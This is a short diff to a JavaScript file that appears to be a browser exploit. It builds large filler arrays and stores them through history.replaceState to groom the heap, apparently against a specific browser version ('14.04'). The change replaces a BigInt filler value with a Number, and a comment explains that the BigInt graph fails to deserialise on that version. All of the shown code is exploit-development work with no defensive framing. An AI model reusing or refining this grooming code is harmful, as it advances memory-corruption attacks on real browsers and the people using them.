@@ -5,8 +5,22 @@ const K = 2;
 const DUPLICATE_INDEX = 2;
 const CONTROL_INDEX = 0xffff;
 const CONTROL_INT = -64000;
-const FILLER_BIGINTS = K - 1;
+const FILLER_SCALARS = K - 1;
 const FILLER_OBJECTS = 0xfffe - K;
+/*
+    The filler's first slot holds a Number, not a BigInt.
+
+    It was `1n << 40n`. On 14.04 that graph does not survive the round trip:
+    history.replaceState() accepts it and history.state throws
+    "TypeError: Unable to deserialize data.", and the one variant that differs
+    only by that single value round-trips cleanly. Measured, not assumed --
+    stage 0c of probe1404.js runs both.
+
+    The slot exists so the serialiser sees a non-object in the array and keeps
+    it dense; nothing in the groom reads the value. 1 << 40 is exact in a
+    double, so a Number carries the same bits into the same eight bytes.
+*/
+const FILLER_SCALAR_BASE = 1099511627776; /* 1 << 40 */
 const EXPECTED_LENGTH = 0x50001;
 const CELL_BYTES = 0x30;
 const FUNCTION_BYTES = 0x20;
@@ -841,9 +855,8 @@ function buildAndStoreGraph() {
   emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
   fillerGraph = new Array(0xfffd);
   let pos = 0;
-  const huge = 1n << 40n;
-  for (let b = 0; b < FILLER_BIGINTS; ++b)
-    fillerGraph[pos++] = huge + BigInt(b);
+  for (let s = 0; s < FILLER_SCALARS; ++s)
+    fillerGraph[pos++] = FILLER_SCALAR_BASE + s;
   for (let o = 0; o < FILLER_OBJECTS; ++o) fillerGraph[pos++] = {};
 
   outerGraph = new Array(CONTROL_INDEX + 1);
